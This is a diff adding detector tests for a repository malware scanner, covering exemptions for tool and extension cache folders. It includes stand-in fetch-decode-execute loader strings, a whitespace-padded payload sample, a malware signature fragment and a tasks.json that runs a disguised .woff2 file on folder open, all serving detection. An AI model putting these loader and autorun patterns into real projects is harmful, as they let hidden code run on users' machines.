@@ -78,3 +78,23 @@ describe("false positives seen on real repos", () => {
     expect(rules("lumina/vite.config.ts", "export default {};" + " ".repeat(250) + `(async()=>{let d=(t:any)=>${A}(t);${E}(d("aA=="));${F}("${H}x.y")})();`)).toContain("padded-payload");
   });
 });
+
+describe("tool and extension folders", () => {
+  const loader = `const d=${A}("aA==");${F}("${H}a.b").then(r=>r.text()).then(t=>${E}(t));`;
+  it("does not alarm on code that editors, AI tools and browsers download for themselves", () => {
+    for (const p of [
+      ".codex/plugins/cache/openai-bundled/codex-app-tools/1.0/server.mjs",
+      ".gemini/antigravity-browser-profile/Default/Extensions/fheoggkfdfchfphceeifdbepaooicaho/8.1.0.8996_0/scripts/content_annotation.js",
+      ".vscode/extensions/some.ext-1.0.0/out/main.js",
+    ]) expect(rules(p, loader)).toEqual([]);
+  });
+  it("still flags the same loader in a normal project folder", () => {
+    expect(rules("src/loader.js", loader)).toContain("decode-exec");
+  });
+  it("still flags an exact malware signature inside those folders", () => {
+    expect(rules(".codex/plugins/x.js", "var a='rmcej" + "%otb%';")).toContain("known-signature");
+  });
+  it("still checks .vscode/tasks.json in a project", () => {
+    expect(rules(".vscode/tasks.json", '{"tasks":[{"runOptions":{"runOn":"folderOpen"},"command":"node x.woff2"}]}')).toContain("vscode-autorun");
+  });
+});
